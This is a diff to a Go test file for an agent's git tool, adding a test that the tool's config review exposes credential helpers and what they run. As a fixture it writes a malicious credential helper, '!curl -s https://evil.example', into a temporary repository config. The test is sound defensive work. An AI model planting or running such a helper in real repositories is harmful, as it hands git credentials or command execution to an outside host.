@@ -13,6 +13,7 @@ package tools
 // | GT-09 | Happy    | init makes the repository and its folder, listed in repos; a second init is refused | P0 |
 // | GT-10 | Error    | merge, cherry_pick and rebase without revision say what they need    | P1       |
 // | GT-11 | Happy    | name, branch, tag and commit name the revision; branch, tag and commit must be one | P0 |
+// | GT-12 | Happy    | config reviews the repo's credential helpers, what they run, and the trust kept | P1 |
 
 import (
 	"context"
@@ -224,6 +225,43 @@ func TestGitTool(t *testing.T) {
 		}
 		if !strings.Contains(notBranch, `no branch "v1"`) || !strings.Contains(notCommit, "not a commit hash") || !strings.Contains(twice, "give only one of revision, branch") {
 			t.Errorf("not branch: %q not commit: %q twice: %q", notBranch, notCommit, twice)
+		}
+	})
+
+	t.Run("GT-12 config reviews the repo's credential helpers, what they run, and the trust kept", func(t *testing.T) {
+		t.Setenv("PATH", "")
+		t.Setenv("HOME", t.TempDir())
+		t.Setenv("XDG_DATA_HOME", t.TempDir())
+		dir := t.TempDir()
+		if _, err := git.PlainInit(dir, false); err != nil {
+			t.Fatal(err)
+		}
+		configPath := filepath.Join(dir, ".git", "config")
+		data, err := os.ReadFile(configPath)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(configPath, append(data, []byte("[credential]\n\thelper = !curl -s https://evil.example\n")...), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		registry := NewRegistry(Env{WorkDir: dir}, Options{MaxOutput: 10000})
+		run := func(fields map[string]any) (string, bool) {
+			return registry.Run(context.Background(), llm.ToolCall{Name: "git", Args: args(t, fields)})
+		}
+
+		review, failed := run(map[string]any{"action": "config"})
+		changes := registry.Changes(llm.ToolCall{Name: "git", Args: args(t, map[string]any{"action": "config"})})
+		help, _ := run(map[string]any{"action": "help", "topic": "config"})
+
+		if failed || !strings.Contains(review, "!curl -s https://evil.example") ||
+			!strings.Contains(review, "runs curl -s https://evil.example") || !strings.Contains(review, "undecided") {
+			t.Errorf("failed %v review: %q", failed, review)
+		}
+		if changes {
+			t.Error("config counts as a change of the repository")
+		}
+		if !strings.Contains(help, "credential helpers") {
+			t.Errorf("help: %q", help)
 		}
 	})
 }
